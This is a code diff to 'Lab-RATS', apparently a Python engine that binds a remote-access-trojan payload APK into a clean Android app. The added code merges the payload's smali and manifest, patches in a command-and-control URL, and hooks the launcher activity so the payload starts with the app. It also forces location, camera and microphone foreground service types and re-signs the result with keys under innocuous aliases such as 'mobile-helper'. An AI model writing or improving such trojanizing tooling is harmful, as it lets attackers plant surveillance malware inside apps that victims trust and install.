@@ -269,6 +269,17 @@ def sanitize_manifest_and_resources(target_dir):
         with open(manifest_path, 'r', encoding='utf-8', errors='ignore') as f:
             content = f.read()
 
+        # Remove Apktool-injected non-standard split attributes from <manifest> root tag
+        split_attr_patterns = [
+            r'android:_ignoredSplitTypes="[^"]*"',
+            r'android:_ignoredTp="[^"]*"',
+            r'android:isSplitRequired="[^"]*"',
+            r'android:requiredSplitTypes="[^"]*"',
+            r'android:splitTypes="[^"]*"'
+        ]
+        for pattern in split_attr_patterns:
+            content = re.sub(pattern, '', content)
+
         hex_map = {
             '0x40000009': 'dataSync|location|specialUse',
             '0x40000001': 'dataSync|specialUse',
@@ -285,8 +296,31 @@ def sanitize_manifest_and_resources(target_dir):
 
         content = re.sub(r'android:foregroundServiceType="0x[0-9a-fA-F]+"', 'android:foregroundServiceType="dataSync|location|camera|microphone|specialUse"', content)
 
+        # Enforce targetSdkVersion >= 24 in AndroidManifest.xml for Android 14+ compatibility
+        if "<uses-sdk" in content:
+            content = re.sub(r'android:minSdkVersion="[0-9]+"', 'android:minSdkVersion="24"', content)
+            content = re.sub(r'android:targetSdkVersion="[0-9]+"', 'android:targetSdkVersion="34"', content)
+        else:
+            uses_sdk_tag = '\n    <uses-sdk android:minSdkVersion="24" android:targetSdkVersion="34"/>'
+            if "<application" in content:
+                content = content.replace("<application", f"{uses_sdk_tag}\n    <application", 1)
+
         with open(manifest_path, 'w', encoding='utf-8') as f:
             f.write(content)
+
+    yml_path = os.path.join(target_dir, "apktool.yml")
+    if os.path.exists(yml_path):
+        try:
+            with open(yml_path, 'r', encoding='utf-8', errors='ignore') as f:
+                yml_content = f.read()
+
+            yml_content = re.sub(r"minSdkVersion:\s*['\"]?\d+['\"]?", "minSdkVersion: '24'", yml_content)
+            yml_content = re.sub(r"targetSdkVersion:\s*['\"]?\d+['\"]?", "targetSdkVersion: '34'", yml_content)
+
+            with open(yml_path, 'w', encoding='utf-8') as f:
+                f.write(yml_content)
+        except Exception:
+            pass
 
     res_dir = os.path.join(target_dir, "res")
     if os.path.exists(res_dir):
@@ -551,7 +585,7 @@ def hook_smali_class(target_dir, class_name, is_app_class=False):
     else:
         new_on_create = (
             "\n.method protected onCreate(Landroid/os/Bundle;)V\n"
-            "    .registers 2\n"
+            "    .locals 2\n"
             f"    invoke-super {{p0, p1}}, {super_class}->onCreate(Landroid/os/Bundle;)V\n"
             + hook_p0 + "\n"
             "    return-void\n"
@@ -593,6 +627,13 @@ def ensure_valid_keystore(keystore_path, storepass, keyalias):
 
     if not os.path.exists(keystore_path):
         log_info(f"Generating fresh keystore at {keystore_path}...")
+        cmd_gen0 = [
+            "keytool", "-genkeypair", "-alias", "mobile-helper",
+            "-keyalg", "RSA", "-keysize", "2048", "-validity", "9125",
+            "-keystore", keystore_path, "-storepass", storepass, "-keypass", storepass,
+            "-dname", "CN=Lab-RATS Developer, O=Lab-RATS.LABS, C=US"
+        ]
+        run_cmd(cmd_gen0)
         cmd_gen1 = [
             "keytool", "-genkeypair", "-alias", "lab-rats-key",
             "-keyalg", "RSA", "-keysize", "2048", "-validity", "9125",
@@ -654,8 +695,15 @@ def recompile_and_sign(apktool_cmd, script_dir, target_dir, output_apk, keystore
         log_err("Neither apksigner nor jarsigner found on system PATH!")
         sys.exit(1)
 
-    if not os.path.exists(output_apk):
-        shutil.copy2(aligned_apk, output_apk)
+    if not os.path.exists(output_apk) or os.path.getsize(output_apk) == 0:
+        try:
+            shutil.copy2(aligned_apk, output_apk)
+        except Exception:
+            pass
+
+    if not os.path.exists(output_apk) or os.path.getsize(output_apk) == 0:
+        log_err("Error: Bound APK generation failed (0-byte output file).")
+        sys.exit(1)
 
     try:
         shutil.copy2(output_apk, os.path.join(script_dir, "bind_output", "bound_target.apk"))
@@ -667,6 +715,30 @@ def recompile_and_sign(apktool_cmd, script_dir, target_dir, output_apk, keystore
 
 def main():
     print(BANNER)
+
+    # 1. Positional CLI Support for bind.sh
+    if len(sys.argv) > 1 and sys.argv[1] == "extract_bundle":
+        if len(sys.argv) >= 4:
+            extract_bundle_if_needed(sys.argv[2], sys.argv[3])
+        sys.exit(0)
+
+    if len(sys.argv) >= 5 and os.path.exists(sys.argv[1]) and os.path.exists(sys.argv[2]):
+        payload_dir = sys.argv[1]
+        target_dir = sys.argv[2]
+        pkg_name = sys.argv[3]
+        web_url = sys.argv[4]
+
+        merge_smali_and_assets(payload_dir, target_dir)
+        patch_c2_url(target_dir, web_url)
+        merge_resources(payload_dir, target_dir)
+        merge_manifests(payload_dir, target_dir)
+        sanitize_manifest_and_resources(target_dir)
+
+        launcher_class = find_launcher_activity(target_dir)
+        hook_launcher_activity(target_dir, launcher_class)
+        sys.exit(0)
+
+    # 2. Standard Argparse CLI
     parser = argparse.ArgumentParser(description="Lab-RATS Smali Surgery & APK Binding Engine")
     parser.add_argument("--target", required=True, help="Path to target clean APK")
     parser.add_argument("--payload", help="Path to Lab-RATS payload APK")
